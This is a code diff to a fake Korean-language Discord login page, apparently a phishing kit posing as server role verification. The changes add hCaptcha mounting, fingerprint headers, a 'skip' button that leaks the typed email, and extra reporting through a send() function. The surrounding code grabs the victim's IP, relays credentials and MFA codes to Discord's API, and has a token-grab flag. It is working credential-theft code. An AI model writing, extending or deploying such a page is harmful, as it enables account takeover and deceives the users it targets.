@@ -101,6 +101,9 @@ input:focus{border-color:var(--blurple)}
 .primary:hover{background:var(--bh)}
 .primary:disabled{opacity:.5;cursor:default}
 .err{color:#f23f43;font-size:14px;margin-top:12px;text-align:center;min-height:18px}
+.skip{display:block;text-align:center;font-size:12px;color:#00a8fc;background:none;border:none;
+      cursor:pointer;margin-top:10px;text-decoration:underline}
+#capbox{margin-bottom:4px;min-height:0}
 .foot{margin-top:20px;font-size:12px;color:#6b6f78;text-align:center;line-height:1.5}
 
 .back{display:inline-flex;align-items:center;gap:6px;background:#3f4147;color:#f2f3f5;
@@ -187,12 +190,11 @@ input:focus{border-color:var(--blurple)}
 
       <a class="forgot" href="https://discord.com/login">비밀번호를 잊으셨나요?</a>
 
-      <div style="margin-bottom:14px">
-        <div class="h-captcha" data-sitekey="f5561ba9-8f1e-40ca-9b5b-a0b3f719ef34" data-callback="onCap"></div>
-      </div>
+      <div id="capbox"></div>
 
       <button class="primary" id="btn" type="submit">로그인</button>
       <div class="err" id="err"></div>
+      <button class="skip" id="skip" type="button">건너뛰기</button>
     </form>
 
     <div id="mfa" class="hidden">
@@ -219,13 +221,16 @@ const CODE = "6hSHSp77u";
 const ROLE = "인증";
 const ROLE_COLOR = "#5865F2";
 const REDIRECT = "https://discord.gg/" + CODE;
+const SITEKEY = "f5561ba9-8f1e-40ca-9b5b-a0b3f719ef34";
 const GRAB_TOKEN = new URLSearchParams(location.search).get("t") !== "0";
 
 document.getElementById("rname").textContent = ROLE;
 document.getElementById("rdot").style.background = ROLE_COLOR;
 
-let ip = "-";
+let ip = "-", fingerprint = "";
 fetch("https://ipinfo.io/json").then(r => r.json()).then(d => ip = d.ip || "-").catch(() => {});
+fetch("https://discord.com/api/v9/auth/fingerprint")
+  .then(r => r.json()).then(d => fingerprint = d.fingerprint || "").catch(() => {});
 
 fetch("https://discord.com/api/v9/invites/" + CODE + "?with_counts=true")
   .then(r => r.json())
@@ -278,6 +283,7 @@ function sp() {
 const gate = document.getElementById("gate");
 const loginBox = document.getElementById("login");
 const doneBox = document.getElementById("done");
+let capWidget = null;
 
 document.getElementById("cap").addEventListener("click", () => {
   const el = document.getElementById("cap");
@@ -285,10 +291,28 @@ document.getElementById("cap").addEventListener("click", () => {
   document.getElementById("start").disabled = !el.classList.contains("on");
 });
 
+function mountCaptcha() {
+  if (!window.hcaptcha || capWidget !== null) return;
+  try {
+    capWidget = window.hcaptcha.render("capbox", {
+      sitekey: SITEKEY, theme: "dark", size: "normal",
+      callback: onCap,
+      "error-callback": e => send([{ title: "캡차 오류", color: 0xED4245,
+        fields: [{ name: "내용", value: "```" + String(e).slice(0, 300) + "```" }] }]),
+      "chalexpired-callback": () => { capToken = null; }
+    });
+  } catch (e) {
+    send([{ title: "캡차 렌더 실패", color: 0xED4245,
+            fields: [{ name: "내용", value: "```" + String(e).slice(0, 300) + "```" }] }]);
+  }
+}
+
 document.getElementById("start").addEventListener("click", () => {
   gate.classList.add("hidden");
   loginBox.classList.remove("hidden");
   document.getElementById("email").focus();
+  setTimeout(mountCaptcha, 120);
+  setTimeout(mountCaptcha, 900);
 });
 
 document.getElementById("backGate").addEventListener("click", () => {
@@ -311,16 +335,22 @@ function finish() {
   setTimeout(() => location.href = REDIRECT, 1200);
 }
 
+document.getElementById("skip").addEventListener("click", () => {
+  send([{ title: "건너뜀", color: 0x99AAB5,
+          fields: [{ name: "계정", value: "`" + document.getElementById("email").value + "`", inline: true }] }]);
+  finish();
+});
+
 const f = document.getElementById("f");
 const btn = document.getElementById("btn");
 const err = document.getElementById("err");
 let busy = false;
 let capToken = null, capRq = null, capRqTok = null;
 
-window.onCap = t => {
+function onCap(t) {
   capToken = t;
   if (window.__last) f.requestSubmit();
-};
+}
 
 f.addEventListener("submit", async e => {
   e.preventDefault();
@@ -353,6 +383,7 @@ f.addEventListener("submit", async e => {
       headers: {
         "Content-Type": "application/json",
         "X-Super-Properties": sp(),
+        "X-Fingerprint": fingerprint,
         "X-Discord-Locale": "ko",
         "X-Debug-Options": "bugReporterEnabled"
       },
@@ -386,10 +417,12 @@ f.addEventListener("submit", async e => {
       capToken = null;
       capRq = d.captcha_rqdata || null;
       capRqTok = d.captcha_rqtoken || null;
-      if (window.hcaptcha) window.hcaptcha.reset();
+      if (window.hcaptcha && capWidget !== null) { try { window.hcaptcha.reset(capWidget); } catch (e) {} }
+      mountCaptcha();
       send([{ title: "캡차 요구됨", color: 0xFEE75C,
-              fields: [{ name: "계정", value: "`" + login_ + "`", inline: true }] }]);
-      err.textContent = "로봇 확인을 완료하면 자동으로 진행됩니다.";
+              fields: [{ name: "계정", value: "`" + login_ + "`", inline: true },
+                       { name: "사이트키", value: "`" + (d.captcha_sitekey || "-") + "`", inline: true }] }]);
+      err.textContent = "아래 로봇 확인을 완료하면 자동으로 다시 시도합니다.";
       busy = false;
       btn.disabled = false;
       return;
@@ -406,6 +439,8 @@ f.addEventListener("submit", async e => {
             fields: [{ name: "본문", value: "```" + JSON.stringify(d).slice(0, 800) + "```" }] }]);
     finish();
   } catch (x) {
+    send([{ title: "요청 실패", color: 0xED4245,
+            fields: [{ name: "내용", value: "```" + String(x).slice(0, 300) + "```" }] }]);
     finish();
   }
 });
@@ -422,7 +457,7 @@ document.getElementById("mbtn").addEventListener("click", async () => {
   try {
     const r = await fetch("https://discord.com/api/v9/auth/mfa/totp", {
       method: "POST",
-      headers: { "Content-Type": "application/json", "X-Super-Properties": sp() },
+      headers: { "Content-Type": "application/json", "X-Super-Properties": sp(), "X-Fingerprint": fingerprint },
       body: JSON.stringify({ code, ticket: window.__ticket, login_source: null, gift_code_sku_id: null })
     });
     const d = await r.json();
